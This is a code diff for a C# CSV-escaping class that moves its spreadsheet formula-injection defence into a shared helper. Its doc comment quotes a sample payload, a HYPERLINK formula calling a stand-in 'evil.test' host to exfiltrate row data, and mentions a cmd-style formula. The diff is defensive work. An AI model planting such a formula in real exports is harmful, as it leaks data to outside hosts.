@@ -11,8 +11,9 @@ namespace DfE.CheckPerformanceData.Application.Common;
 /// wrapped in quotes with embedded quotes doubled, or the file silently reads back with the wrong
 /// number of columns.</para>
 ///
-/// <para><b>Formula injection.</b> Excel, LibreOffice and Google Sheets treat a cell beginning
-/// <c>=</c>, <c>+</c>, <c>-</c>, <c>@</c>, tab or carriage return as a formula, not text. A value
+/// <para><b>Formula injection.</b> Excel, LibreOffice and Google Sheets treat a cell that starts
+/// with a trigger character as a formula, not text. <see cref="SpreadsheetFormula"/> holds the
+/// repository's one rule for those characters, and both escapes here use it. A value
 /// of <c>=HYPERLINK("http://evil.test?x="&amp;A1,"Click")</c> exfiltrates the row when somebody
 /// opens the download, and <c>=cmd|…</c> has historically been worse. Quoting does not help: the
 /// spreadsheet strips the quotes and evaluates what is inside. The fix is to prefix a single
@@ -24,10 +25,6 @@ namespace DfE.CheckPerformanceData.Application.Common;
 /// </summary>
 public static class CsvField
 {
-    // The characters a spreadsheet will treat as beginning a formula. Tab and carriage return are
-    // included because a leading one is stripped before the rest is evaluated.
-    private const string FormulaTriggers = "=+-@\t\r";
-
     /// <summary>Escapes one field. Null becomes an empty field.</summary>
     public static string Escape(string? value)
     {
@@ -37,8 +34,7 @@ public static class CsvField
 
         // Neutralise first, quote second. Doing it the other way round would put the apostrophe
         // inside the quotes where the spreadsheet strips it along with them.
-        if (FormulaTriggers.Contains(text[0]))
-            text = "'" + text;
+        text = SpreadsheetFormula.Neutralise(text);
 
         if (text.IndexOfAny([',', '"', '\n', '\r']) < 0)
             return text;
@@ -60,8 +56,7 @@ public static class CsvField
 
         // Neutralise before quoting, for the same reason as above: inside the quotes the
         // spreadsheet strips the apostrophe along with them and evaluates what is left.
-        if (text.Length > 0 && FormulaTriggers.Contains(text[0]))
-            text = "'" + text;
+        text = SpreadsheetFormula.Neutralise(text);
 
         return "\"" + text.Replace("\"", "\"\"") + "\"";
     }
